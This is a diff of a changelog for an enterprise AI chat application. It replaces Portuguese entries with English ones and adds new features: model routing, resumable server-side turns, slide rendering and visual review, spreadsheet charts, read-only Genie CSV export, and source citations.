-  `decideRoute` e `effectiveReasoning` puros e o evento `model_router` sem texto de mensagem. Ainda não está
-  ligado a nenhum turno e não muda nenhum comportamento; o roteador de intenção não foi alterado.
-- **Roteamento inteligente ligado ao turno (T4), seguro em sombra.** As três rotas que geram um turno (`/api/chat`,
-  `/continue` e `/regenerate`) passam pela mesma fiação em `prepareTurn`/`finishTurn`, atrás do modo da política
-  (`off`, `shadow`, `on`; `MODEL_ROUTER=off` desliga tudo). Em `on`, uma conversa que escolhe o modelo `auto` roda o
-  modelo e o esforço de raciocínio decididos pelo OpenJev (o cliente recebe o evento SSE `model_route` antes do
-  primeiro token); um modelo concreto escolhido pelo usuário nunca chama o roteador, e execuções de agentes
-  (headless) nunca são roteadas. Em `shadow` (o padrão), todo turno interativo pergunta ao roteador só para medir:
-  a decisão nunca é aplicada e o turno não espera pela resposta. Qualquer falha cai no nível Balanced sem campo de
-  raciocínio, o comportamento de hoje.
-- **Registro do roteamento por resposta** (migração `0037_model_routing`: coluna `chat_messages.model_route`, JSONB,
-  só DDL e idempotente; sem tabela nem política novas). `GET /api/sessions/:id/messages` devolve `model_route`
-  (modo, rota, `applied`, decisão, status e latência do roteador, tokens). O custo da chamada entra no razão como o
-  tipo `model_route` (como `intent_openjev`), descartado se o turno é cancelado, e o `backfill-usage` o inclui. O
-  evento `model_router` e o registro não levam o texto da mensagem nem da resposta. O commit da resposta nunca
-  espera o roteador em sombra: se ele já respondeu, o registro vai junto; senão é gravado na mensagem logo depois
-  (só pela dona, uma vez), e a linha do razão só é escrita com o registro. `model_route` é devolvido apenas à dona
-  da conversa, nunca a quem lê por compartilhamento ao vivo nem a membros de projeto.
-- **Roteamento inteligente no cliente (T5): "Automático" no seletor, o chip "Auto → modelo · nível" e a seção do admin.**
-  O seletor de modelo oferece **Automático** só quando `GET /api/models` diz `routing.available` (modo `on` com os três
-  níveis ativos); escolhê-lo grava `auto` no `localStorage` e na conversa, e o controle de esforço de raciocínio some (o
-  OpenJev escolhe o nível, então o turno não envia `reasoning_effort`). Conversas novas começam em Automático quando o
-  roteamento está ligado; uma escolha explícita vale para aquela conversa e nunca passa pelo roteador. Se o admin desliga
-  o roteamento com uma conversa em Automático, ela volta ao modelo padrão do catálogo em vez de enviar `auto`.
-- **Chip da resposta** "Auto → <modelo> · <nível>" (ou "Padrão" quando o roteador não pediu esforço), com a divulgação do
-  custo do roteador ("roteado pelo OpenJev") no mesmo padrão da intenção. Ele aparece ao vivo pelo evento SSE
-  `model_route` e, depois do turno, pelo registro `model_route` que só a dona da conversa recebe; sem registro (quem lê
-  por compartilhamento ao vivo, modo sombra, respostas antigas) fica o chip comum do modelo.
-- **Seção "Roteamento inteligente" na aba Modelos (admin):** modo desligado / sombra / ligado (o "ligado" com selo
-  Beta), três seletores com os modelos de chat ativos (Complexo, Equilibrado, Rápido), avisos do `tierStatus` (sem
-  definição, modelo desativado, sem imagens) e mensagens claras para o 503 `catalog_unavailable` e para cada código 400.
-  Textos em pt, en e es.
-- **Base de armazenamento dos turnos destacados (migração 0039).** As tabelas `turn_runs` (uma execução por
-  turno, no máximo uma `running` por conversa, com lease por instância e pedido de cancelamento) e
-  `turn_events` (os eventos do turno em lotes, para reconectar depois de recarregar a aba) e o módulo
+- **Spreadsheet charts become native Excel charts with the format the model chose.** The type (bar, line, area, combo,
+  scatter, bubble, histogram, waterfall, pie, donut, slope) and the format (title, axes with log scale and number format, second
+  axis, per-point labels, highlight of a point or series, 100% stacking, sorting, legend, target lines) now come out in the
+  `.xlsx` as editable chart parts (`c:dPt`, `c:dLbl`, `c:logBase`, `c:numFmt`), with the colors, ink and font of the selected design
+  system. A sort over an unsorted table plots from a hidden `_prism_charts` range (live copies of the
+  cells, the table does not change); target lines and waterfalls use the same range. Annotations Excel does not draw (notes, bands)
+  become a one-line caption below the chart. Types Excel does not draw (box, treemap, funnel, sankey, bullet, dumbbell, KPI,
+  point map) stay as the table, with a note; the server never swaps the type. v1 spreadsheets and charts come out byte for byte as before.
+- **`update_chart` also edits a spreadsheet's chart** (`s:<planilha>:<aba>:<n>`): only that chart's type and format change,
+  the table (the data) stays identical and the spreadsheet becomes the next version through the same path as `update_spreadsheet`, with the same
+  isolation (409 while the spreadsheet is being edited; from another chat, another person, deleted or a malformed id all give the same "não encontrado").
+- **Charts that Excel does not draw get an image in the spreadsheet.** Box, treemap, funnel, sankey, bullet and dumbbell
+  (and a waterfall that crosses zero) come out in the `.xlsx` with the table and a PNG of the chart beside it, drawn on
+  the server from the same SVG as the deck (`@resvg/resvg-wasm`, no native addon, no browser). The text uses the embedded
+  IBM Plex Sans font (OFL license, `shared/chart/fonts/NOTICE`) and the colors are those of the selected design system.
+  The title goes in the cell above the image and a note below says it is a static image. If the image exceeds the size
+  limit (1.5 MB) or the rasterizer is not available, the spreadsheet keeps the table with the earlier note. The build
+  copies the `.wasm` to `server-dist/resvg_bg.wasm`; the rollback bundle (`legacy.cjs`) does not carry the rasterizer and
+  keeps the table and the note.
+- **A spreadsheet's table feeds each type the way it expects.** Funnel reads the first value column; treemap, the positive
+  values; bullet, value and target (the second column); box groups rows by a repeating category (or one box per column);
+  sankey reads source, target (a text column) and value, or a flow matrix (rows are sources, columns are targets).
+- **Server side of the "Baixar resultado completo (CSV)" download for Genie One answers.** Genie returns only 50 sample rows
+  to the app (5,000 at most, in its internal block), so the CSV of a chat table never contained the full result. The
+  server now stores, alongside the tool call, the SQL that Genie ran (`chat_tool_calls.result_refs`, migration 0035; the
+  SQL never goes to the browser) and, on demand, runs that SQL again with the token **of the person downloading**
+  (Statement Execution, `EXTERNAL_LINKS` + CSV), so Unity Catalog row filters and masks apply as they do in Genie. The file
+  is streamed without being held in memory: a single BOM, a single header, formula protection (`=`, `+`, `-`, `@`) only on
+  text columns, a 1 GiB cap (`GENIE_EXPORT_MAX_BYTES` can only lower the cap), and the statement is cancelled when the
+  browser disconnects or after 10 minutes. The chat owner can export and, in a project chat, so can any project member,
+  each with their own identity; someone who received a live share cannot export. Routes: `POST
+  /api/sessions/:id/messages/:messageId/tool-calls/:callId/full-export`, `GET|DELETE /api/full-exports/:exportId` and `GET
+  /api/full-exports/:exportId/file`. The feature ships **off**: only `GENIE_FULL_EXPORT=on` turns it on (any other value, or none, leaves the four routes returning 404 and removes `exportRefs` from the message payload, so the interface shows nothing). The button in the interface comes in the next task.
+- **Read-only enforced by Databricks, not by our parser.** The stored SQL comes from a model and a `SELECT` can have a side
+  effect (`SELECT create_file(...)` writes files), and a text analyzer cannot prove otherwise. So the export execution
+  swaps the downloader's token for one limited to `sql:restricted-query` (`/oidc/v1/token`) and sends the statement with only that token:
+  the workspace refuses DML, DDL and volume access in that session. If the exchange fails, the route answers `503 readonly_unavailable` and **no**
+  statement is sent (there is no fallback to the full token); the interface should offer "Abrir na Genie". The restricted token makes a single
+  request and is not stored; status, blocks and cancellation use the downloader's token, because the workspace refuses them for the restricted token.
+- **Only what Genie ran successfully can be exported.** An item enters `result_refs` only if `genie_get_query_result` reports
+  `ready` and `SUCCEEDED`, and the SQL is stored byte for byte (if it contains NUL or a lone surrogate, which `jsonb` cannot store, the item is not exportable).
+  The text check became shape-only (`isSingleSelectStatement`): a single `SELECT`/`WITH ... SELECT` query. The list of forbidden
+  words was removed, and columns named `set`, `use`, `call` or `copy` work again.
+- **Warning about external references when importing a design system kit.** When importing a `.zip` or folder, the
+  Import report now lists, by host and type, the external content the kit keeps (Google Fonts `<link>` or
+  `@import`, CDN fonts and images in `url()`, `<img src="https://…">`), explains that it is
+  blocked to prevent data leakage and advises putting the files inside the `.zip`. The warning does not
+  block the import and nothing that is stored changes. The user guide (en, pt-BR, es) gained the
+  corresponding section. The cards' local scripts (file or inline) are also included: every http(s) URL in a text literal becomes an "outro" reference, once per host and file (there may be false positives; we prefer that to missing a loader). The inspector for already-imported templates does not show the list: the stored HTML has already lost the external
+  `<link>` and `<script>`, so recomputing it would be incomplete.
+- **Observability page for admins (`#/observability`).** The Activity tab shows, for 7, 30 or 90 days, the totals, the
+  turns per day, the users (with a per-user breakdown, which is recorded in the audit) and the breakdowns by type, model,
+  tool and artifact type. The Audit tab lists the admins' audit trail, with action and author filters and
+  pagination. Metadata only: the page never shows the content of chats or artifacts. There is no sidebar entry for those who
+  are not admins, and the direct link shows "apenas administradores".
+- **The agent approval queue lives in the Observability Center.** The "Aprovações de agentes" tab approves, rejects and revokes
+  broad agent shares (rejecting and revoking require a reason of 1 to 500 characters), and the sidebar entry and the tab
+  itself show how many requests are waiting for a decision. With the agent settings off, the tab and the counter
+  disappear.
+- **The bell notifies when an admin revokes one of your shares**, with the reason shown as text (pt, en and es).
+- **Model router core (T3).** New System One client (`server/systemOne.ts`, never throws; a 404
+  suspends the endpoint for 10 minutes) and the router core (`server/modelRouter.ts`): two
+  `choice` questions (complexity level and reasoning level, set `r1`), a hard 1 s limit,
+  pure `decideRoute` and `effectiveReasoning`, and the `model_router` event with no message text. It is not yet
+  wired into any turn and changes no behavior; the intent router was not changed.
+- **Smart routing wired into the turn (T4), safe in shadow mode.** The three routes that generate a turn (`/api/chat`,
+  `/continue` and `/regenerate`) go through the same wiring in `prepareTurn`/`finishTurn`, behind the policy mode
+  (`off`, `shadow`, `on`; `MODEL_ROUTER=off` turns everything off). In `on`, a conversation that picks the `auto` model runs the
+  model and the reasoning effort decided by OpenJev (the client receives the `model_route` SSE event before the
+  first token); a concrete model chosen by the user never calls the router, and agent runs
+  (headless) are never routed. In `shadow` (the default), every interactive turn asks the router only to measure:
+  the decision is never applied and the turn does not wait for the response. Any failure falls back to the Balanced level with no
+  reasoning field, which is today's behavior.
+- **Per-response routing record** (migration `0037_model_routing`: column `chat_messages.model_route`, JSONB,
+  DDL only and idempotent; no new table or policy). `GET /api/sessions/:id/messages` returns `model_route`
+  (mode, route, `applied`, decision, router status and latency, tokens). The call's cost goes into the ledger as the
+  `model_route` type (like `intent_openjev`), discarded if the turn is cancelled, and `backfill-usage` includes it. The
+  `model_router` event and the record carry neither the message text nor the response text. The response commit never
+  waits for the shadow router: if it has already answered, the record goes along; otherwise it is written to the message right after
+  (only by the owner, once), and the ledger row is only written with the record. `model_route` is returned only to the owner
+  of the conversation, never to someone reading through live sharing nor to project members.
+- **Smart routing on the client (T5): "Automático" in the picker, the "Auto → modelo · nível" chip and the admin section.**
+  The model picker offers **Auto** only when `GET /api/models` says `routing.available` (mode `on` with all three
+  tiers active); choosing it stores `auto` in `localStorage` and in the conversation, and the reasoning effort control
+  disappears (OpenJev picks the tier, so the turn does not send `reasoning_effort`). New conversations start in Auto
+  when routing is on; an explicit choice applies to that conversation and never goes through the router. If the admin
+  turns routing off while a conversation is in Auto, it goes back to the catalog's default model instead of sending
+  `auto`.
+- **Response chip** "Auto → <modelo> · <nível>" (or "Padrão" when the router did not ask for effort), with the router
+  cost disclosure ("roteado pelo OpenJev") in the same pattern as intent. It appears live via the `model_route` SSE event
+  and, after the turn, via the `model_route` record that only the conversation owner receives; with no record (someone
+  reading through live sharing, shadow mode, old responses) the regular model chip is shown.
+- **"Roteamento inteligente" section in the Models tab (admin):** mode off / shadow / on (the "ligado" with a Beta badge), three
+  selectors with the active chat models (Complex, Balanced, Fast), `tierStatus` warnings (no definition, model
+  disabled, no images) and clear messages for the 503 `catalog_unavailable` and for each 400 code. Text in pt, en and
+  es.
+- **Storage foundation for detached turns (migration 0039).** The `turn_runs` tables (one run per
+  turn, at most one `running` per conversation, with a per-instance lease and a cancellation request) and
+  `turn_events` (the turn's events in batches, to reconnect after reloading the tab) and the module
   `server/db/turnRuns.ts` (`createTurnRun`, `appendTurnEvents`, `finishTurnRun`, `requestCancel`,
-  `activeTurnForSession`, `readTurnEvents`, `recoverExpired`). Ainda não há rota nem executor: nada muda para
-  quem usa o app. Cada consulta é restrita ao dono (RLS com FORCE, duas políticas `aitr_*` na forma InitPlan,
-  sem leitura de administrador) e o token do usuário nunca é gravado. Os eventos seguem uma sequência sem
-  buracos (um lote que não começa em `last_seq + 1` é recusado com `TurnSeqError`; reenviar o mesmo intervalo com eventos diferentes também, sem renovar o lease). Se o processo de um
-  membro do projeto morrer, a próxima pessoa que abrir um turno naquela conversa recupera o lease vencido na
-  mesma transação (duas políticas `aitr_runs_recover*`, só metadados da execução, com o vencimento medido no relógio
-  do servidor, nunca em um parâmetro que o papel do app possa definir; os eventos continuam invisíveis).
-- **Os turnos do chat continuam rodando quando a aba é recarregada ou fechada, e a resposta é salva.** Os três
-  caminhos (`/api/chat`, continuar e regenerar) agora rodam num `TurnRunner` no servidor, separado da requisição
-  HTTP: fechar a aba só desanexa o cliente, nunca cancela a chamada ao modelo. Cada evento recebe um número
-  (`id:` do SSE; o primeiro quadro é `run`), é gravado em lotes (a cada 250 ms) e pode ser retomado com
-  `GET /api/turns/:id/events` (`Last-Event-ID` ou `?after=`); `GET /api/sessions/:id/turn` diz se há um turno
-  ativo. **Parar** (`POST /api/turns/:id/cancel`) mantém o texto parcial com um aviso; o teto de 10 minutos
-  (`TURN_MAX_MS`) e o desligamento do servidor fazem o mesmo. Um turno por chat em todas as instâncias (409
-  `turn_in_flight`, código `turn_busy`) e no máximo `TURN_MAX_ACTIVE_PER_USER` (3) por usuário (429
-  `turn_limit`). `TURN_RUNNER=0` restaura o comportamento anterior, sem mudança de esquema. O `id:` de cada evento vai no mesmo bloco do `data:` (um `EventSource` nativo vê `lastEventId` e reenvia `Last-Event-ID`); o limite por usuário é contado e inserido de forma atômica; se o armazenamento da execução estiver indisponível o turno é recusado com 503 `turn_storage_unavailable` (nunca roda sem rastreio); um 401 do gateway num turno do usuário é registrado como `token_expired`.
-- **A resposta volta depois de recarregar a página (item 27).** O turno agora roda no servidor, e o cliente o
-  acompanha: ao abrir (ou recarregar) um chat com um turno em andamento, a resposta reaparece do início, sem
-  texto duplicado, e termina normalmente. Uma conexão que cai (rede, aba em segundo plano) reconecta sozinha em
-  `GET /api/turns/:id/events?after=<último seq>`, e voltar para a aba (`visibilitychange`) reconecta também. O
-  botão de parar chama `POST /api/turns/:id/cancel` e o texto parcial fica salvo. Um turno interrompido pelo
-  servidor mostra o aviso "interrompida" com **Continuar**. Textos em pt, en e es.
-- **Host de renderização de slides no servidor** (`server/slideRender/`): um Chromium headless, iniciado só no primeiro uso, que renderiza um slide offline (toda requisição abortada, política `default-src 'none'`, service workers bloqueados) e devolve o relatório do verificador de slides e, se pedido, o PNG. No máximo 2 páginas ao mesmo tempo, fila de 16 com recusa imediata no 19º trabalho, 10 s por trabalho, fechamento após 5 min parado, reinício após queda com recuo e um disjuntor (3 quedas em 5 min desligam por 10 min). O processo filho não recebe nenhum segredo (só `PATH`, `HOME`, `TMPDIR`, `LANG`, `LD_LIBRARY_PATH` e o caminho de fontes) e o sandbox do Chromium fica ligado. Se o navegador não inicia, `available()` é falso e quem chama recebe um erro claro, sem derrubar nada. Nenhum turno o usa ainda.
-- **Verificador de slides `shared/slideLint` (base da revisão visual de decks).** Dado um slide renderizado, aponta
-  estouro de texto, itens fora do palco, sobreposição, quase-alinhamento, espaçamento irregular, contraste (axe-core),
-  fonte fora do design system, imagem quebrada, token CSS indefinido e slide vazio, cada achado com regra, elemento e
-  evidência. As regras são genéricas (geometria e estilo computado), sem nada de um DS específico. Ainda não está
-  ligado à geração.
-- **Baseline visual de decks (slides T3).** `scripts/deck-visual-baseline.mjs` gera decks pelo motor real (servidor local contra o gateway), mede cada slide com o verificador `shared/slideLint` e escreve relatório e contact sheets; 10 prompts (6 pt, 2 en, 2 es), um design system de controle neutro e um subconjunto de 10 decks congelados em `scripts/fixtures/deck-baseline/`. É a régua do BEFORE/AFTER da melhoria de fidelidade ao design system.
-- **Os slides carregam o CSS do próprio design system.** As classes que o design system define nos seus slides
-  (`.card`, `.eyebrow`, listas, marcadores desenhados com `::before`…) agora chegam ao slide: o servidor deriva a folha
-  de estilo dos slides de exemplo (só `data:` URLs, sem `@import`, no máximo 256 KB, sem regras de `html`/`body`) e o
-  documento do slide a carrega numa camada de cascata abaixo das regras do palco, então nenhum CSS de design system muda
-  o tamanho de 1280×720. Decks novos nascem na versão 2 do documento (`meta.docVersion`); decks antigos continuam
-  renderizando exatamente como antes. O contrato de geração avisa o modelo de que essas classes já estão carregadas.
-- **O .pptx exporta o que o design system desenha com `::before` e `::after`.** Pontos, filetes e setas viram formas e
-  texto nativos; um marcador de texto na margem de um item de lista vira o marcador nativo da lista, com o recuo
-  pendurado.
-- **Prompts da revisão visual.** O pedido de correção (achados do verificador mais o HTML do slide, citados como
-  dados) e o pedido de visão (inclui o logo claro sobre fundo claro) ficam prontos para o laço de revisão.
-- **Slides montados ao vivo, parte por parte**: cada slide é gerado em streaming e o estúdio mostra o título e depois os blocos à medida que o modelo escreve, em vez de esperar o slide inteiro. O servidor emite `deck_slide_delta` (trechos só-de-acréscimo, no máximo 10 por segundo por slide, passando pelo mesmo sanitizador do slide final); o `deck_slide` final continua sendo a fonte da verdade. O estúdio acompanha o slide em construção até o usuário navegar; depois disso nunca rouba o foco. Vale nas três rotas de turno (chat, continuar e regenerar) e no replay após reconectar.
-- **Exportar tabelas do chat para CSV e Excel.** Toda tabela renderizada (markdown, bloco `table` e pivô) tem os
-  botões "CSV" e "Excel (.xlsx)". O CSV segue a RFC 4180 (UTF-8 com BOM, células que uma planilha executaria como
-  fórmula levam apóstrofo). No Excel, números pt-BR/en ("1.234,56", "R$ 1.234,56", "12,5%") viram células numéricas
-  (percentual com formato %), datas ISO viram datas e o resto fica como texto. O nome do arquivo vem do título da
-  tabela ou do chat, com sufixo de data. O ExcelJS é carregado sob demanda no navegador (chunk separado).
-- **Núcleo das citações de fontes (C1, ainda sem efeito visível).** Novos módulos puros: `shared/citations`
-  (leitura dos marcadores `[[S1]]` e `[[?u1|valor]]`, ignorando código, e as formas persistidas `{{cite:…}}` e
-  `{{unc:…}}`) e `server/citations` (registro de fontes por turno com limites de 24 por turno e 10 por chamada,
-  linha de fontes para o modelo, política de citação que só existe quando há fonte possível, resolução que descarta
-  ids desconhecidos e remove marcadores canônicos forjados pelo modelo, e extração das tabelas de um SQL do Genie).
-  Nada é ligado ao turno ainda; a variável `CITATIONS=off` já desliga a política.
-- **Fontes do turno ligadas ao chat e salvas com a mensagem (C2, atrás de `CITATIONS`).** Cada resposta com dados agora
-  registra as fontes que as ferramentas realmente usaram, derivadas só de dados estruturados: as tabelas lidas pelo SQL
-  que o Genie executou (com o link "Abrir no Catalog Explorer" montado no servidor a partir do host do workspace), os
-  documentos e páginas do Vector Search, os resultados da busca na web e a URL lida pelo `web_fetch`, a função do Unity
-  Catalog e o nome da ferramenta MCP externa (nunca o texto do resultado). Python e geração de imagem nunca viram fonte.
-  Os anexos da última mensagem entram igualmente em `/api/chat`, `/continue`, `/regenerate` e nas execuções de agente.
-  O servidor atribui `S1`, `S2`… por turno e avisa o modelo por uma linha ao fim de cada resultado; a política de
-  citação só entra no prompt em turnos com fonte possível (após a política de ferramentas), então conversa simples não
-  gasta nenhum token a mais. Os marcadores `[[S1]]` viram `{{cite:n}}` ao fim do turno, ids desconhecidos são
-  descartados e a lista numerada é gravada em `chat_messages.sources` (migração `0018_message_sources`, limite de 64 KB).
-  O stream ganha o evento `source` e o evento `blocks` passa a ser enviado também quando só há fontes. O histórico
-  reenviado ao modelo remove `{{cite:…}}` e mantém só o texto dos valores provisórios. `CITATIONS=off` desliga política,
-  linha de fontes e resolução; fontes já gravadas continuam sendo devolvidas. Sem mudança visível até a interface (C4).
-- **Marcas de incerteza no servidor (bloco `uncertainty`).** Quando um valor da resposta é provisório, o modelo
-  pode marcá-lo no texto (`[[?u1|0,2 p.p.]]`) e explicá-lo num bloco `uncertainty`. O servidor valida cada item:
-  no máximo 3 por resposta, `id` `u1`…`u99`, rótulo (até 80 caracteres) e motivo (até 300) obrigatórios,
-  confiança só `low` ou `medium` (valor confiante nunca é marcado), fontes só entre as da própria resposta
-  (reescritas para os números exibidos) e a data de revisão só quando está entre hoje e 400 dias e aparece nas
-  evidências do turno (resultado de ferramentas, anexos ou texto do usuário, em ISO, dd/mm e dia + mês em
-  en/pt/es). Marca sem item válido vira texto simples; item sem marca aparece só como cartão. A política de
-  citações ganha um parágrafo de ~100 tokens com as quatro condições, só em turnos de dados e desligado com
+  `activeTurnForSession`, `readTurnEvents`, `recoverExpired`). There is no route or executor yet: nothing changes for
+  those who use the app. Each query is restricted to the owner (RLS with FORCE, two `aitr_*` policies in the InitPlan form,
+  with no administrator read) and the user's token is never stored. Events follow a gapless sequence
+  (a batch that does not start at `last_seq + 1` is refused with `TurnSeqError`; resending the same range with different events is also refused, without renewing the lease). If the process of a
+  project member dies, the next person who opens a turn in that conversation recovers the expired lease in the
+  same transaction (two `aitr_runs_recover*` policies, run metadata only, with the expiry measured on the server clock,
+  never in a parameter that the app role can set; the events remain invisible).
+- **Chat turns keep running when the tab is reloaded or closed, and the answer is saved.** The three
+  paths (`/api/chat`, continue and regenerate) now run in a server-side `TurnRunner`, separate from
+  the HTTP request: closing the tab only detaches the client, it never cancels the model call. Each
+  event gets a number (the SSE `id:`; the first frame is `run`), is written in batches (every
+  250 ms) and can be resumed with `GET /api/turns/:id/events` (`Last-Event-ID` or `?after=`);
+  `GET /api/sessions/:id/turn` says whether there is an active turn. **Stop**
+  (`POST /api/turns/:id/cancel`) keeps the partial text with a notice; the 10-minute ceiling
+  (`TURN_MAX_MS`) and server shutdown do the same. One turn per chat across all instances (409
+  `turn_in_flight`, code `turn_busy`) and at most `TURN_MAX_ACTIVE_PER_USER` (3) per user (429
+  `turn_limit`). `TURN_RUNNER=0` restores the previous behavior, with no schema change. Each event's
+  `id:` goes in the same block as its `data:` (a native `EventSource` sees `lastEventId` and re-sends
+  `Last-Event-ID`); the per-user limit is counted and inserted atomically; if the run storage is
+  unavailable the turn is refused with 503 `turn_storage_unavailable` (it never runs untracked); a
+  gateway 401 on a user turn is recorded as `token_expired`.
+- **The answer comes back after reloading the page (item 27).** The turn now runs on the server, and
+  the client follows it: when opening (or reloading) a chat with a turn in progress, the answer
+  reappears from the start, with no duplicated text, and finishes normally. A dropped connection
+  (network, background tab) reconnects on its own at `GET /api/turns/:id/events?after=<último seq>`,
+  and returning to the tab (`visibilitychange`) reconnects too. The stop button calls
+  `POST /api/turns/:id/cancel` and the partial text is saved. A turn interrupted by the server shows
+  the "interrompida" notice with **Continue**. Texts in pt, en and es.
+- **Server-side slide rendering host** (`server/slideRender/`): a headless Chromium, started only on first use, that renders a slide offline (every request aborted, `default-src 'none'` policy, service workers blocked) and returns the slide checker's report and, if requested, the PNG. At most 2 pages at a time, queue of 16 with immediate refusal at the 19th job, 10 s per job, shutdown after 5 min idle, restart after a crash with backoff and a circuit breaker (3 crashes in 5 min turn it off for 10 min). The child process receives no secrets (only `PATH`, `HOME`, `TMPDIR`, `LANG`, `LD_LIBRARY_PATH` and the font path) and the Chromium sandbox stays on. If the browser does not start, `available()` is false and callers get a clear error, without bringing anything down. No turn uses it yet.
+- **Slide checker `shared/slideLint` (basis for the visual review of decks).** Given a rendered slide, it flags
+  text overflow, items outside the stage, overlap, near-alignment, uneven spacing, contrast (axe-core),
+  a font outside the design system, a broken image, an undefined CSS token, and an empty slide, each finding with rule, element, and
+  evidence. The rules are generic (geometry and computed style), with nothing from a specific DS. It is not yet
+  wired to generation.
+- **Deck visual baseline (slides T3).** `scripts/deck-visual-baseline.mjs` generates decks through the real engine (local server against the gateway), measures each slide with the `shared/slideLint` checker and writes a report and contact sheets; 10 prompts (6 pt, 2 en, 2 es), a neutral control design system and a subset of 10 frozen decks in `scripts/fixtures/deck-baseline/`. It is the BEFORE/AFTER yardstick for the design system fidelity improvement.
+- **Slides load the design system's own CSS.** The classes the design system defines in its slides
+  (`.card`, `.eyebrow`, lists, markers drawn with `::before`…) now reach the slide: the server derives the style
+  sheet from the example slides (only `data:` URLs, no `@import`, at most 256 KB, no `html`/`body` rules) and the
+  slide document loads it in a cascade layer below the stage rules, so no design system CSS changes
+  the 1280×720 size. New decks are born at document version 2 (`meta.docVersion`); old decks keep
+  rendering exactly as before. The generation contract tells the model that those classes are already loaded.
+- **The .pptx exports what the design system draws with `::before` and `::after`.** Dots, rules and arrows become native shapes and
+  text; a text marker in the margin of a list item becomes the list's native bullet, with a
+  hanging indent.
+- **Visual review prompts.** The fix request (verifier findings plus the slide HTML, quoted as data) and the vision
+  request (including the light logo on a light background) are ready for the review loop.
+- **Slides built live, part by part**: each slide is generated in streaming and the studio shows the title and then the blocks as the model writes, instead of waiting for the whole slide. The server emits `deck_slide_delta` (append-only chunks, at most 10 per second per slide, passing through the same sanitizer as the final slide); the final `deck_slide` remains the source of truth. The studio follows the slide being built until the user navigates; after that it never steals focus. It applies to all three turn routes (chat, continue and regenerate) and to replay after reconnecting.
+- **Visual review of decks** (`server/deckReview.ts`, on by default in `app.yaml`: `DECK_VISUAL_REVIEW=full`; an absent variable in the code means `off`). With `check` or `full`, each generated slide is rendered in the render host, checked by the slide checker and fixed by the deck's own model: the fix is kept only if the score really improves and it brings no new error rule; it never removes or invents a number, never drifts from the text (Jaccard ≥ 0.85), never brings a remote image and never touches a design system image (id, `srcset` or `<source>` of the `<picture>`). In `full` mode there is also a vision pass per slide (a serious defect produces a fix). The deck is never blocked: what cannot be fixed is delivered and reported (`meta.review`, counts only). It applies on the 3 turn routes (chat, continue, regenerate), in `create_deck`/`update_deck` and in the studio's AI edit (`/tweak`, in preview and when saving). During the review the deck is in the `reviewing` phase (a manual save gets 409 `deck_busy`); the fixes stay in memory and write a single version. New events: `deck_slide_review`, `deck_review_summary`. The summary (`meta.review`) is a server result: it stays in the turn's memory, tied to the exact set of reviewed slides, and the commit attaches it only to that content; nothing the model writes in a block becomes a review. The cost limits are applied before each call (token reservation with a conservative input estimate and a 25% margin, `max_tokens` capped to what remains, a tail deadline aborts what is in flight). The token cap is not absolute, because the provider counts the input: the real usage is always recorded, missing or partial usage charges the whole reservation, once the cap is reached no call is admitted, and the only possible excess is the sum of the input-estimate errors of the calls in flight at that moment (up to 4 slide workers at the same time). Any remaining finding leaves the review `incomplete`, and the version records `incomplete` (migration 0053). A vision-guided fix is kept when it does not make things worse (equal or lower score, no new error rule); the rounds guided by the checker still require a strict improvement.
+- **Visual review feedback in the deck studio and the chat.** While a deck is built and reviewed, each slide on the rail carries a chip that follows the review (building, checking, fixing, then ok, fixed or "n alerts"), and the studio shows a banner ("Building slides (n of total)", then "Reviewing the deck visually: you can browse, editing is back when it finishes"). During the review the editor is off; slide navigation, the rail and Present stay free, and the studio never moves the user off the slide they chose. A finished review is summarised in the studio and in the chat card from the persisted review counts, listing each alert left as slide number, rule and the element's text snippet (the review now persists up to 20 leftover findings with the deck; telemetry and logs stay counts-only; older decks show the rule counts); a review with alerts left or slides skipped is shown as a warning, never as success, and a review that could not run says the deck was delivered without verification (nothing is shown when the review is off). Texts in Portuguese, English and Spanish.
+- **Export chat tables to CSV and Excel.** Every rendered table (markdown, `table` block and pivot) has the
+  "CSV" and "Excel (.xlsx)" buttons. The CSV follows RFC 4180 (UTF-8 with BOM, cells that a spreadsheet would execute as a
+  formula get an apostrophe). In Excel, pt-BR/en numbers ("1.234,56", "R$ 1.234,56", "12,5%") become numeric cells
+  (percentages with % format), ISO dates become dates and the rest stays as text. The file name comes from the
+  table's or the chat's title, with a date suffix. ExcelJS is loaded on demand in the browser (separate chunk).
+- **Source-citation core (C1, no visible effect yet).** New pure modules: `shared/citations`
+  (reading the `[[S1]]` and `[[?u1|valor]]` markers, ignoring code, and the persisted forms `{{cite:…}}` and
+  `{{unc:…}}`) and `server/citations` (per-turn source registry with limits of 24 per turn and 10 per call,
+  sources line for the model, a citation policy that only exists when a source is possible, resolution that discards
+  unknown ids and removes canonical markers forged by the model, and extraction of the tables from a Genie SQL).
+  Nothing is wired to the turn yet; the `CITATIONS=off` variable already turns the policy off.
+- **Turn sources wired into the chat and saved with the message (C2, behind `CITATIONS`).** Each response with data now
+  records the sources the tools actually used, derived only from structured data: the tables read by the SQL
+  that Genie executed (with the "Abrir no Catalog Explorer" link built on the server from the workspace host), the Vector Search
+  documents and pages, the web search results and the URL read by `web_fetch`, the Unity
+  Catalog function and the external MCP tool name (never the result text). Python and image generation never become a source.
+  The attachments of the last message enter the same way in `/api/chat`, `/continue`, `/regenerate` and agent runs.
+  The server assigns `S1`, `S2`… per turn and tells the model through a line at the end of each result; the citation
+  policy only goes into the prompt on turns with a possible source (after the tool policy), so a simple conversation
+  spends no extra tokens. The `[[S1]]` markers become `{{cite:n}}` at the end of the turn, unknown ids are
+  dropped and the numbered list is stored in `chat_messages.sources` (migration `0018_message_sources`, 64 KB limit).
+  The stream gains the `source` event and the `blocks` event is now also sent when there are only sources. The history
+  resent to the model removes `{{cite:…}}` and keeps only the text of the provisional values. `CITATIONS=off` turns off the policy,
+  the sources line and the resolution; sources already stored are still returned. No visible change until the interface (C4).
+- **Uncertainty marks on the server (`uncertainty` block).** When a value in the response is provisional, the model
+  can mark it in the text (`[[?u1|0,2 p.p.]]`) and explain it in an `uncertainty` block. The server validates each
+  item: at most 3 per response, `id` `u1`…`u99`, label (up to 80 characters) and reason (up to 300) required,
+  confidence only `low` or `medium` (a confident value is never marked), sources only among the response's own
+  (rewritten to the displayed numbers) and the review date only when it falls between today and 400 days out and
+  appears in the turn's evidence (tool results, attachments or user text, in ISO, dd/mm and day + month in
+  en/pt/es). A mark with no valid item becomes plain text; an item with no mark appears only as a card. The citation
+  policy gains a ~100-token paragraph with the four conditions, only in data turns and turned off with
   `CITATIONS=off`.
-- **Data de revisão e imagens anexadas.** O servidor só consegue conferir datas que estão em texto (sua mensagem,
